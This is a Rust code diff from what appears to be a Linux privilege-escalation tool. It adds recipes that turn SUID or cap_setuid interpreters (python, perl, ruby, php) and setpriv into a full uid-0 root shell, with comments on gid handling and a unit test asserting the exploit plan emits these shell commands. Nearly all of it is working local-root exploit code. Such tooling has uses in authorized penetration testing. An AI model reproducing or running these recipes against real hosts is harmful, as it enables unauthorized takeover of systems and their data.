@@ -288,6 +288,8 @@ fn cap_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
     let b = norm_bin(bin);
     let pair = |v: String, r: String| Some((v, Some(r)));
     match b.as_str() {
+        // cap_setuid alone does not grant CAP_SETGID, so these only call setuid(0): the shell
+        // is uid=0(root) with the caller's gid (a full root shell; setgid(0) would EPERM).
         "python" | "python2" | "python3" => pair(
             format!("{path} -c 'import os;os.setuid(0);os.system(\"id\")'"),
             format!("{path} -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'"),
@@ -488,7 +490,12 @@ pub fn build_plan(report: &EnumReport) -> Vec<Exploit> {
 const REAL_ROOT_FIXES: &[&str] = &[
     "python3 -c 'import os;os.setgid(0);os.setuid(0);os.execl(\"/bin/sh\",\"sh\")'",
     "python -c 'import os;os.setgid(0);os.setuid(0);os.execl(\"/bin/sh\",\"sh\")'",
-    "perl -e '$ENV{PATH}=\"/bin:/usr/bin\"; $)=0; $<=0; exec \"/bin/sh\";'",
+    "perl -e '$ENV{PATH}=\"/bin:/usr/bin\"; $(=0; $)=0; $<=0; $>=0; exec \"/bin/sh\";'",
+    "ruby -e 'Process::Sys.setgid(0);Process::Sys.setuid(0);exec \"/bin/sh\"'",
+    "php -r 'posix_setgid(0);posix_setuid(0);system(\"/bin/sh\");'",
+    // setpriv works on hosts without any interpreter: util-linux ships it on
+    // Debian/Ubuntu/Arch/Fedora and busybox provides the same applet on Alpine/minimal images.
+    "setpriv --reuid=0 --regid=0 --clear-groups /bin/sh",
 ];
 
 /// Inspect the session's `id` output: returns `(euid_is_zero, real_uid_is_zero)`.
@@ -855,6 +862,65 @@ mod tests {
             .iter()
             .any(|e| e.title.contains("/etc/sudoers.d is writable")));
         assert!(plan.iter().any(|e| e.vector == "groups"));
+    }
+
+    #[test]
+    fn full_root_recipes_drop_into_a_uid0_shell() {
+        let s = Summary {
+            suid_bins: vec![
+                "/usr/bin/python2.7".into(),
+                "/usr/bin/perl5.30".into(),
+                "/usr/bin/ruby9.9".into(),
+                "/usr/bin/php8.9".into(),
+                "/usr/bin/bash".into(),
+                "/usr/bin/find".into(),
+            ],
+            cap_bins: vec!["/usr/bin/python3.99 cap_setuid=ep".into()],
+            ..Default::default()
+        };
+        let plan = build_plan(&report_with(s));
+        let exploit = |title: &str| {
+            plan.iter()
+                .find(|e| e.title == title)
+                .unwrap_or_else(|| panic!("missing exploit {title}"))
+        };
+        let py = exploit("SUID python2.7")
+            .rootify
+            .clone()
+            .unwrap_or_default();
+        assert!(py.contains("os.setgid(0);os.setuid(0)"), "{py}");
+        assert!(py.contains("os.execl(\"/bin/sh\",\"sh\")"), "{py}");
+        let perl = exploit("SUID perl5.30").rootify.clone().unwrap_or_default();
+        assert!(perl.contains("$(=0; $)=0; $<=0; $>=0;"), "{perl}");
+        let ruby = exploit("SUID ruby9.9").rootify.clone().unwrap_or_default();
+        assert!(ruby.contains("/tmp/.conch-rb.rb"), "{ruby}");
+        assert!(
+            ruby.contains("Process::Sys.setgid(0);Process::Sys.setuid(0)"),
+            "{ruby}"
+        );
+        let php = exploit("SUID php8.9");
+        assert!(php.verify.contains("posix_geteuid"), "{}", php.verify);
+        let php_root = php.rootify.clone().unwrap_or_default();
+        assert!(
+            php_root.contains("posix_setgid(0);posix_setuid(0)"),
+            "{php_root}"
+        );
+        // cap_setuid has no CAP_SETGID: setuid(0) only (setgid(0) would fail with EPERM).
+        let cap = exploit("cap_setuid on python3.99")
+            .rootify
+            .clone()
+            .unwrap_or_default();
+        assert!(cap.contains("os.setuid(0);os.system(\"/bin/sh\")"), "{cap}");
+        assert!(!cap.contains("setgid"), "{cap}");
+        // euid-root shells (bash -p, sh -p, find -exec ...) are normalised by REAL_ROOT_FIXES.
+        assert!(REAL_ROOT_FIXES
+            .iter()
+            .any(|f| f.contains("os.setgid(0);os.setuid(0)")));
+        assert!(REAL_ROOT_FIXES.iter().any(|f| f.starts_with("perl ")));
+        assert!(REAL_ROOT_FIXES.iter().any(|f| f.starts_with("ruby ")));
+        assert!(REAL_ROOT_FIXES
+            .iter()
+            .any(|f| f.contains("setpriv --reuid=0 --regid=0 --clear-groups /bin/sh")));
     }
 
     #[test]
